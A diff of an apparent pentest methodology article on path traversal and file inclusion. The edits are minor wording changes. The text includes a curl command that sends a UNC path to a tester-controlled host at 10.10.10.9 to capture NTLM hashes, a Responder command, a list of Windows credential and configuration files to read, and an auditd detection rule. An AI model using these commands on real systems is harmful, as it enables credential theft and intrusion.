@@ -23,7 +23,7 @@ The classic walk from read to execution writes attacker-controlled content into 
 
 Remote file inclusion is nearly extinct in the wild because `allow_url_include` has been Off by default in PHP for over fifteen years, but it survives in legacy internal tooling, in appliance firmware, and in Java paths that load classes or resources from URLs. Where it exists it is trivially Critical; where it does not, the exposed include points almost always still accept local paths, so the enumeration work transfers intact. The transferable skill is inclusion-point discovery -- finding the parameter that decides which file the server loads -- and the inclusion source is a configuration detail you test after, not before. This is also why traversal methodology belongs in every internal-network engagement: inclusion points on internal Java services and management interfaces are found the same way as on the web tier, and the internal ones rarely have even the minimal filtering the internet-facing tier accumulated.
 
-## Windows estates and second-order reads
+## Windows estates and the reads that matter
 
 ```
 # non-destructive NTLM-capture canary via a UNC traversal value
@@ -32,7 +32,7 @@ curl -s "https://target/download.php?file=\\\\10.10.10.9\\share\\x" --max-time 5
 sudo responder -I eth0 -v
 ```
 
-On Windows the grammar changes: backslashes, drive letters (`C:\`), and UNC paths (`\\attacker\share\x`) that fire NTLM authentication at a host you control -- which turns the traversal into a hash-capture primitive via SMB, testable non-destructively with `responder -I eth0` and a canary UNC path. The second-order reads matter more than the first: readable `web.config` means connection strings and machineKey values; readable `C:\Windows\System32\inetsrv\config\applicationHost.config` means every IIS binding and credential; readable `C:\inetpub\logs\LogFiles\` means a record of every request anyone made, including other attackers'; readable `GroupPolicy` script paths means deployment passwords. A traversal is an enumeration primitive, and treating it as one -- building a filesystem map, reading configs, extracting credentials, pivoting off them -- is what separates the finding that gets a Low from the chain that gets a Critical.
+On Windows the grammar changes: backslashes, drive letters (`C:\`), and UNC paths (`\\attacker\share\x`) that fire NTLM authentication at a host you control -- which turns the traversal into a hash-capture primitive via SMB, testable non-destructively with `responder -I eth0` and a canary UNC path. The follow-on reads matter more than the first: readable `web.config` means connection strings and machineKey values; readable `C:\Windows\System32\inetsrv\config\applicationHost.config` means every IIS binding and credential; readable `C:\inetpub\logs\LogFiles\` means a record of every request anyone made, including other attackers'; readable `GroupPolicy` script paths means deployment passwords. A traversal is an enumeration primitive, and treating it as one -- building a filesystem map, reading configs, extracting credentials, pivoting off them -- is what separates the finding that gets a Low from the chain that gets a Critical.
 
 ## What defenders get wrong, and what remains observable
 
@@ -49,7 +49,7 @@ Defense fails in consistent patterns: blocklists on literal `../` that miss enco
 
 The durable server-side telemetry for the read itself is syscall-level: an `auditd` rule such as `-a always,exit -F arch=b64 -S openat -F path=/etc/shadow -F success=1` catches the read no matter how the web layer encoded it. Every traversal I have found in the last five years was in hand-written file handling; the frameworks solved this class, and the custom code never got the memo.
 
-A field note that shapes how I scope: on a two-week engagement I found the sink on day one in a branded PDF-export feature the client called "harmless internal tooling", and the read chain (`web.config` -> internal API credentials -> domain foothold) consumed more billable hours than the entire external perimeter combined. The client's own threat model had ranked the endpoint as Informational because no security scanner ever flagged it -- the disguise is the point.
+A scoping lesson: on a two-week engagement I found the sink on day one in a branded PDF-export feature the client called "harmless internal tooling", and the read chain (`web.config` -> internal API credentials -> domain foothold) consumed more billable hours than the entire external perimeter combined. The client's own threat model had ranked the endpoint as Informational because no security scanner ever flagged it -- the disguise is the point.
 
 **A traversal is not a file-read bug -- it is an unauthenticated seat at the server's filesystem, and the file you read first should always be the one that ends the engagement.**
 
